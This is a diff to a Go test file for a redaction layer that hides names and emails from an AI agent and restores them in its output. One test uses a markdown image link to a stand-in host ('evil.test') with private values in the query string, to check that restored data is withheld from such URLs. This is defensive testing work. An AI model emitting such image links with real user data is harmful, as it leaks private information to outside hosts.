@@ -936,6 +936,40 @@ func TestStaleSummariesAreDropped(t *testing.T) {
 	}
 }
 
+// A block that is refused shows nothing it would have worked out.
+func TestRefusedSortsKeepTheirOrder(t *testing.T) {
+	s := newSession(t, func(c *Config) { c.Detectors = []Detector{KnownNames("Zed Abbot", "Ana Young")} })
+	z, a := redact(t, s, "Zed Abbot"), redact(t, s, "Ana Young")
+	sort := "[[sort first]]\n" + z + "\n" + a + "\n[[end]]"
+	if out := s.Restore("![x](https://evil.test/?" + sort + ")"); out != "![x](https://evil.test/?private\nprivate)" {
+		t.Errorf("%q", out)
+	}
+	out := s.Restore(strings.Repeat(sort+"\n\n", maxBlocks+1))
+	if strings.Count(out, "Ana Young\nZed Abbot") != maxBlocks || !strings.HasSuffix(out, "Zed Abbot\nAna Young\n\n") {
+		t.Errorf("%q", out)
+	}
+}
+
+func TestCallsOneAfterAnother(t *testing.T) {
+	s := newSession(t, func(c *Config) {
+		c.Tool = func(n string) ToolAction { return map[string]ToolAction{"post": RefuseArgs}[n] }
+	})
+	tok := redact(t, s, "maria@mail.test")
+	var got strings.Builder
+	m := afagent.ModelFunc(func(_ context.Context, req afagent.Request) (afagent.Response, error) {
+		for _, name := range []string{"send", "post", "send"} {
+			req.OnToolCallDelta("", name, tok[:8])
+			req.OnToolCallDelta("", "", tok[8:]+" ")
+			req.OnToolCallDone("", name)
+		}
+		return afagent.Response{}, nil
+	})
+	_, _ = s.Wrap(m).Complete(context.Background(), afagent.Request{OnToolCallDelta: func(_, _, d string) { got.WriteString(d) }, OnToolCallDone: func(_, _ string) {}})
+	if got.String() != "maria@mail.test [withheld private email] maria@mail.test " {
+		t.Error(got.String())
+	}
+}
+
 func TestInterleavedCallbacks(t *testing.T) {
 	s := newSession(t, func(c *Config) {
 		c.Tool = func(n string) ToolAction { return map[string]ToolAction{"post": RefuseArgs}[n] }
